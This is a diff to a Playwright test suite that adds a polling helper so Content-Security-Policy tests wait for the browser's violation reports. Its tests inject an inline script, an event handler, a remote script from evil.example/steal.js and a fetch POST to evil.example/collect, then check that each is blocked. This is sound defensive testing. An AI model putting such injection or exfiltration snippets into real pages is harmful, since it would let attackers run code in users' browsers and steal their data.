@@ -746,15 +746,28 @@ def test_a_fresh_analysis_also_shows_the_expiry(page):
 
 # ---- the Content-Security-Policy really blocks what it should
 
+def wait_for_violation(page, directive, blocked=''):
+    """Wait until the browser has reported the expected CSP violation, then return it.
+
+    Violations arrive asynchronously through an exposed function, so a fixed sleep either wastes time or
+    races: a report landing after the test cleared the list would fail the fixture's teardown instead.
+    """
+    for _ in range(100):  # up to 5 s; waiting through Playwright keeps its events flowing
+        for v in page.csp_violations:
+            if directive in v and blocked in v:
+                return v
+        page.wait_for_timeout(50)
+    raise AssertionError(f'no {directive} violation was reported; got {page.csp_violations}')
+
+
 def test_an_injected_inline_script_does_not_run(page):
     page.evaluate("""() => {
         const script = document.createElement('script');
         script.textContent = 'window.__pwned = true';
         document.body.appendChild(script);
     }""")
-    page.wait_for_function('true')
+    wait_for_violation(page, 'script-src')
     assert page.evaluate('window.__pwned') is None
-    assert any('script-src' in v for v in page.csp_violations)
     page.csp_violations.clear()  # expected here; the fixture would otherwise fail the test
 
 
@@ -765,7 +778,7 @@ def test_an_injected_inline_event_handler_does_not_run(page):
         img.src = 'x';
         document.body.appendChild(img);
     }""")
-    page.wait_for_timeout(300)
+    wait_for_violation(page, 'script-src')
     assert page.evaluate('window.__pwned') is None
     page.csp_violations.clear()
 
@@ -776,8 +789,7 @@ def test_a_script_from_another_site_is_not_loaded(page):
         script.src = 'https://evil.example/steal.js';
         document.body.appendChild(script);
     }""")
-    page.wait_for_timeout(300)
-    assert any('script-src' in v and 'evil.example' in v for v in page.csp_violations)
+    wait_for_violation(page, 'script-src', 'evil.example')
     page.csp_violations.clear()
 
 
@@ -785,8 +797,7 @@ def test_the_page_cannot_send_data_to_another_site(page):
     result = page.evaluate("""() => fetch('https://evil.example/collect', {method: 'POST', body: 'x'})
         .then(() => 'sent', () => 'blocked')""")
     assert result == 'blocked'
-    page.wait_for_timeout(300)  # the browser reports the violation just after the request fails
-    assert any('connect-src' in v for v in page.csp_violations)
+    wait_for_violation(page, 'connect-src')  # the browser reports it just after the request fails
     page.csp_violations.clear()
 
 
